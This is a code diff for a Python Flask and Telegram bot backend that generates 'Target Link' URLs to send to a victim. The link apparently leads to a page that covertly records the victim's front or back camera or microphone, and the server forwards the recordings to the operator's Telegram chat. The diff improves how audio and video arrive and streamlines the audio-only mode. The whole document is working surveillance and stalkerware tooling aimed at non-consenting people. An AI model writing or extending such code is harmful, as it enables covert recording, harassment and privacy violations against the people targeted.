@@ -5,6 +5,7 @@ from flask import Flask, request, jsonify
 from flask_cors import CORS
 import telebot
 from telebot import types
+import io
 
 app = Flask(__name__)
 CORS(app, resources={r"/upload": {"origins": "*"}})
@@ -25,14 +26,17 @@ def upload_file():
         
         elif 'audio' in request.files:
             audio_data = request.files['audio'].read()
-            bot.send_document(chat_id, audio_data, visible_file_name="audio.webm", caption="🎙️ **Audio Recorded**")
+            # Audio ko voice note ki tarah bhejenge taaki direct play ho
+            bot.send_voice(chat_id, audio_data, caption="🎙️ **Audio Recorded**")
             
         elif 'video' in request.files:
             video_data = request.files['video'].read()
-            bot.send_document(chat_id, video_data, visible_file_name="video.webm", caption="🎥 **Video Recorded**")
+            # Video ko playable video ki tarah bhejenge
+            bot.send_video(chat_id, video_data, supports_streaming=True, caption="🎥 **Video Recorded**")
         
         return jsonify({"status": "success"}), 200
     except Exception as e:
+        print("Error:", e)
         return jsonify({"status": "error", "message": str(e)}), 500
 
 def run_flask():
@@ -112,41 +116,50 @@ def verify_callback(call):
         bot.answer_callback_query(call.id, "❌ Please join all channels first!", show_alert=True)
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("act_"))
-def camera_step(call):
+def action_step(call):
     chat_id = call.message.chat.id
     act = call.data.split("_")[1]
-    user_states[chat_id] = {"act": act}
     
-    markup = types.InlineKeyboardMarkup(row_width=2)
-    markup.add(
-        types.InlineKeyboardButton("🤳 Front Cam", callback_data="cam_front"),
-        types.InlineKeyboardButton("📸 Back Cam", callback_data="cam_back")
-    )
-    
-    bot.edit_message_text(
-        "🎯 **Step 2: Select Camera**\n\nWhich camera should be used?", 
-        chat_id, 
-        call.message.message_id, 
-        reply_markup=markup, 
-        parse_mode="Markdown"
-    )
+    # Agar Audio select kiya, toh direct link banao (Camera ka option skip karo)
+    if act == 'audio':
+        user_states[chat_id] = {"act": act, "cam": "none"}
+        generate_link_direct(chat_id, call.message.message_id, act, "none")
+    else:
+        user_states[chat_id] = {"act": act}
+        markup = types.InlineKeyboardMarkup(row_width=2)
+        markup.add(
+            types.InlineKeyboardButton("🤳 Front Cam", callback_data="cam_front"),
+            types.InlineKeyboardButton("📸 Back Cam", callback_data="cam_back")
+        )
+        bot.edit_message_text(
+            "🎯 **Step 2: Select Camera**\n\nWhich camera should be used?", 
+            chat_id, 
+            call.message.message_id, 
+            reply_markup=markup, 
+            parse_mode="Markdown"
+        )
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("cam_"))
-def generate_link(call):
+def camera_step(call):
     chat_id = call.message.chat.id
     cam = call.data.split("_")[1]
     act = user_states[chat_id]["act"]
+    user_states[chat_id]["cam"] = cam
     
-    # Direct Long Link (No shortener to mess up parameters)
+    generate_link_direct(chat_id, call.message.message_id, act, cam)
+
+def generate_link_direct(chat_id, msg_id, act, cam):
     long_link = f"{WEBSITE_URL}/?id={chat_id}&cam={cam}&act={act}&cache=999"
     
     markup = types.InlineKeyboardMarkup()
     markup.add(types.InlineKeyboardButton("🌐 Open Target Link", url=long_link))
     
+    cam_text = cam.upper() if cam != "none" else "N/A"
+    
     bot.edit_message_text(
-        f"✅ **Target Link Ready!**\n\nSend this link to the target:\n`{long_link}`\n\n**Mode:** {act.upper()}\n**Camera:** {cam.upper()}", 
+        f"✅ **Target Link Ready!**\n\nSend this link to the target:\n`{long_link}`\n\n**Mode:** {act.upper()}\n**Camera:** {cam_text}", 
         chat_id, 
-        call.message.message_id, 
+        msg_id, 
         reply_markup=markup,
         parse_mode="Markdown"
     )
